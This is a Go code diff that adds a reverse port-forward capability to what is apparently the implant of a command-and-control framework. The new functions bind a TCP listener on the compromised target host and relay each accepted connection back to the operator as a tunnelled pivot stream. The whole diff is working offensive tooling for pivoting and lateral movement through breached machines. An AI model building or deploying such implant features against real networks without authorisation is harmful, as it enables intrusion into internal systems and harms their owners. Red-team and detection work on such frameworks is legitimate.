@@ -30,6 +30,7 @@ const (
 type implantPivotStream struct {
 	id           uint32
 	conn         net.Conn
+	listener     net.Listener
 	pty          bool
 	send         chan []byte
 	done         chan struct{}
@@ -42,7 +43,12 @@ type implantPivotStream struct {
 func (s *implantPivotStream) close() {
 	s.closeOnce.Do(func() {
 		close(s.done)
-		_ = s.conn.Close()
+		if s.listener != nil {
+			_ = s.listener.Close()
+		}
+		if s.conn != nil {
+			_ = s.conn.Close()
+		}
 	})
 }
 
@@ -53,10 +59,11 @@ type implantPivot struct {
 	outbound      []*pb.Frame
 	outboundBytes int
 	seq           uint64
+	nextIngressID uint32
 }
 
 func newImplantPivot(logger *slog.Logger) *implantPivot {
-	return &implantPivot{logger: logger, streams: make(map[uint32]*implantPivotStream)}
+	return &implantPivot{logger: logger, streams: make(map[uint32]*implantPivotStream), nextIngressID: 2}
 }
 
 func (p *implantPivot) enqueue(streamID uint32, msg *pb.PivotMessage) error {
@@ -158,9 +165,12 @@ func (p *implantPivot) HandleFrame(frame *pb.Frame) error {
 	p.mu.Unlock()
 	switch body := msg.Body.(type) {
 	case *pb.PivotMessage_Open:
-		if strings.EqualFold(strings.TrimSpace(body.Open.GetProtocol()), "pty") {
+		switch strings.ToLower(strings.TrimSpace(body.Open.GetProtocol())) {
+		case "pty":
 			go p.openPTYStream(id, body.Open)
-		} else {
+		case "reverse":
+			go p.openReverseListener(id, body.Open)
+		default:
 			go p.openStream(id, body.Open.GetHost(), body.Open.GetPort())
 		}
 	case *pb.PivotMessage_PtyResize:
@@ -191,6 +201,10 @@ func (p *implantPivot) HandleFrame(frame *pb.Frame) error {
 	case *pb.PivotMessage_Close:
 		p.logger.Debug("implant pivot close frame", "stream", id, "half_close", body.Close.GetHalfClose(), "is_reset", body.Close.GetIsReset())
 		if s == nil {
+			return nil
+		}
+		if s.listener != nil {
+			p.closeStream(id)
 			return nil
 		}
 		if body.Close.GetIsReset() {
@@ -226,6 +240,114 @@ func (p *implantPivot) precheckOpen(id uint32) bool {
 		return false
 	}
 	return true
+}
+
+// openReverseListener binds a target-side TCP listener and turns every
+// accepted connection into an implant-initiated Pivot stream identified by a
+// server-assigned even stream id. The control stream id stays alive until the
+// operator closes or resets the reverse forward.
+func (p *implantPivot) openReverseListener(id uint32, open *pb.PivotOpen) {
+	if !p.precheckOpen(id) {
+		return
+	}
+	bindHost := strings.TrimSpace(open.GetHost())
+	if bindHost == "" {
+		bindHost = "127.0.0.1"
+	}
+	port := open.GetPort()
+	if port == 0 || port > 65535 || strings.ContainsAny(bindHost, "\x00\r\n") {
+		_ = p.enqueue(id, &pb.PivotMessage{Body: &pb.PivotMessage_OpenResult{
+			OpenResult: &pb.PivotOpenResult{Ok: false, Error: "reverse bind host/port invalid"},
+		}})
+		return
+	}
+	ln, err := net.Listen("tcp", net.JoinHostPort(bindHost, strconv.FormatUint(uint64(port), 10)))
+	if err != nil {
+		_ = p.enqueue(id, &pb.PivotMessage{Body: &pb.PivotMessage_OpenResult{
+			OpenResult: &pb.PivotOpenResult{Ok: false, Error: err.Error()},
+		}})
+		return
+	}
+	p.mu.Lock()
+	if _, exists := p.streams[id]; exists || len(p.streams) >= maxPivotStreams {
+		p.mu.Unlock()
+		_ = ln.Close()
+		_ = p.enqueue(id, &pb.PivotMessage{Body: &pb.PivotMessage_OpenResult{
+			OpenResult: &pb.PivotOpenResult{Ok: false, Error: "stream limit reached"},
+		}})
+		return
+	}
+	stream := &implantPivotStream{
+		id: id, listener: ln, send: make(chan []byte, 1), done: make(chan struct{}),
+		sendCredit: pivotInitialCredit, creditSignal: make(chan struct{}, 1),
+	}
+	p.streams[id] = stream
+	p.mu.Unlock()
+	p.logger.Debug("implant reverse listener opened", "stream", id, "address", ln.Addr().String())
+	if err := p.enqueue(id, &pb.PivotMessage{Body: &pb.PivotMessage_OpenResult{
+		OpenResult: &pb.PivotOpenResult{Ok: true},
+	}}); err != nil {
+		p.closeStream(id)
+		return
+	}
+	go p.acceptReverseLoop(stream, id)
+}
+
+func (p *implantPivot) allocIngressStreamID() (uint32, bool) {
+	p.mu.Lock()
+	defer p.mu.Unlock()
+	if len(p.streams) >= maxPivotStreams {
+		return 0, false
+	}
+	next := p.nextIngressID
+	if next < 2 || next%2 != 0 {
+		next = 2
+	}
+	for attempts := 0; attempts < maxPivotStreams+1; attempts++ {
+		id := next
+		next += 2
+		if next < 2 || next > 0xfffffffc {
+			next = 2
+		}
+		if _, exists := p.streams[id]; !exists {
+			p.nextIngressID = next
+			return id, true
+		}
+	}
+	return 0, false
+}
+
+func (p *implantPivot) acceptReverseLoop(listener *implantPivotStream, listenerID uint32) {
+	for {
+		conn, err := listener.listener.Accept()
+		if err != nil {
+			p.mu.Lock()
+			_, active := p.streams[listenerID]
+			p.mu.Unlock()
+			if active {
+				_ = p.enqueue(listenerID, &pb.PivotMessage{Body: &pb.PivotMessage_Close{
+					Close: &pb.PivotClose{IsReset: true},
+				}})
+				p.closeStream(listenerID)
+			}
+			return
+		}
+		peer := ""
+		if conn.RemoteAddr() != nil {
+			peer = conn.RemoteAddr().String()
+		}
+		newID, ok := p.allocIngressStreamID()
+		if !ok {
+			_ = conn.Close()
+			continue
+		}
+		p.logger.Debug("implant reverse connection accepted", "listener", listenerID, "stream", newID, "peer", peer)
+		// registerStream sends OpenResult first, then starts read/write loops;
+		// the accepted stream id is even and never collides with server ids.
+		p.registerStream(newID, conn, false, &pb.PivotOpenResult{
+			Ok: true, ParentStreamId: listenerID, Peer: peer,
+		}, "peer", peer)
+	}
 }
 
 func (p *implantPivot) openStream(id uint32, host string, port uint32) {
